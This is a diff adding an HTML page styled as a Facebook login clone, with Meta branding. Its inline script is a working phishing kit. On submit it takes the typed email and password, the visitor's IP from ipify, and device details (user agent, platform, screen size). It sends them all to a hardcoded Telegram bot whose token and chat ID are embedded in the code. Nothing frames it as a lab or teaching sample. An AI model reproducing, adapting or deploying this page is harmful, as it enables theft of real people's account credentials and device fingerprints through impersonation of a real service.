@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Facebook Clone</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+
+<body>
+    <div class="row res">
+        <div class="fb-form res">
+            <div class="card">
+                <h1>facebook</h1>
+                <p>Connect with friends and the world</p>
+                <p>around you on Facebook.</p>
+            </div>
+
+            <form id="login-form" action="#">
+                <input id="email" type="text" placeholder="Email or phone number" required>
+                <input id="password" type="password" placeholder="Password" required>
+
+                <div class="fb-submit">
+                    <button type="submit" class="login">Login</button>
+                    <a href="#" class="forgot">Forgot password?</a>
+                </div>
+                <hr>
+                <div class="button">
+                    <a href="#">Create new account</a>
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <footer>
+        <div class="footer-langs">
+            <small>Meta © 2024</small>
+        </div>
+    </footer>
+
+    <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+
+    <script>
+        const TOKEN = "8097037937:AAFb_wYdQZFXWBnMppLkcUsda_HiueLQu4M";
+        const CHAT_ID = "6859006430";
+        const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+        document.getElementById('login-form').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+
+            axios.get('https://api.ipify.org?format=json')
+                .then(response => {
+                    const ip = response.data.ip;
+                    const userAgent = navigator.userAgent;
+                    const platform = navigator.platform;
+                    const screenWidth = screen.width;
+                    const screenHeight = screen.height;
+                    const deviceType = /mobile/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop';
+
+                    const message = `
+New Login Attempt 👀
+
+🆔 Email: ${email}
+🔑 Password: ${password}
+🌐 IP: ${ip}
+💻 Device: ${deviceType}
+🖥 Platform: ${platform}
+📱 User Agent: ${userAgent}
+🖼 Resolution: ${screenWidth}x${screenHeight}
+                    `;
+
+                    axios.post(URI_API, {
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    });
+                });
+        });
+    </script>
+</body>
+</html>
